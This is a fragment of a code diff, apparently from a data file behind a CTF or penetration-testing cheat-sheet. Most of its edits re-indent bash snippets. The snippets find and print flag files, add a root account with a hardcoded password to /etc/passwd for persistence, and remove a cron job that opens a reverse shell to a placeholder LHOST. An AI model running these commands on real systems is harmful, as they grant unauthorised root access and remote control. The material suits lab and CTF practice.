 find / \\( -iname "local.txt" -o -iname "proof.txt" \\) -exec sh -c 'echo -e "\\n[+] $1"; cat "$1"' _ {} \\; 2>/dev/null
 
 # 2. search for the files 'user.txt' and 'root.txt' (HTB)
 find / \\( -iname "user.txt" -o -iname "root.txt" \\) -exec sh -c 'echo -e "\\n[+] $1"; cat "$1"' _ {} \\; 2>/dev/null`,
-                code_language: bash,
-            },
-            {
-                title: "Persistence",
-                description: "Techniques for acquiring persistence on a unix-system",
-                code: `# 1. Add root user tempUserG:DiffPword951 if doesn't already exist
+                    code_language: bash,
+                },
+                {
+                    title: "Persistence",
+                    description: "Techniques for acquiring persistence on a unix-system",
+                    code: `# 1. Add root user tempUserG:DiffPword951 if doesn't already exist
 grep -q '^tempUserG:' /etc/passwd || echo "tempUserG:$(openssl passwd -1 DiffPword951):0:0::/root:/bin/bash" >> /etc/passwd
 
 # 2. add a cron job that calls with a reverse bash shell for every minute
@@ -1121,12 +1041,12 @@ grep -q '^tempUserG:' /etc/passwd || echo "tempUserG:$(openssl passwd -1 DiffPwo
 
 # remove the cron job
 crontab -l 2>/dev/null | grep -Fv "/dev/tcp/{{LHOST}}/{{LPORT}}" | crontab -`,
-                code_language: bash,
-            }
-        ]
-    },
+                    code_language: bash,
+                }
+            ]
+    }
+    ,
 ]
-
 
 // {
 //     title: "",
